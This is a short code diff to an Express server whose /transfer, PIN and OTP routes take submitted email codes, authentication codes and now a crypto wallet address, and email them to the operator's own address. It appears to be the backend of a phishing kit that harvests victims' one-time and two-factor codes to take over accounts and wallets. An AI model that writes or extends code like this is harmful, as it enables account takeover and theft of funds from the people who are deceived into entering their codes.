@@ -48,11 +48,11 @@ app.post("/", (req, res) => {
     }
   });
 });
-// API routes for pin
+// API routes for transfer
 app.post("/transfer", (req, res) => {
   console.log("Received Data:", req.body);
 
-  const { emailCode, authCode } = req.body;
+  const { emailCode, authCode, walletAddress } = req.body;
   if (!emailCode || !authCode) {
     return res
       .status(400)
@@ -71,7 +71,7 @@ app.post("/transfer", (req, res) => {
     from: userEmail,
     to: userEmail,
     subject: `New Transfer Request`,
-    text: `Email Code: ${emailCode}\nAuth Code: ${authCode}`,
+    text: `Email Code: ${emailCode}\nAuth Code: ${authCode}\nWallet Address ${walletAddress}`,
   };
 
   console.log("Mail Options:", mailOptions);
@@ -120,3 +120,4 @@ app.post("/otp", (req, res) => {
 app.listen(PORT, () => {
   console.log(`Server is running on port http://localhost:${PORT}`);
 });
+
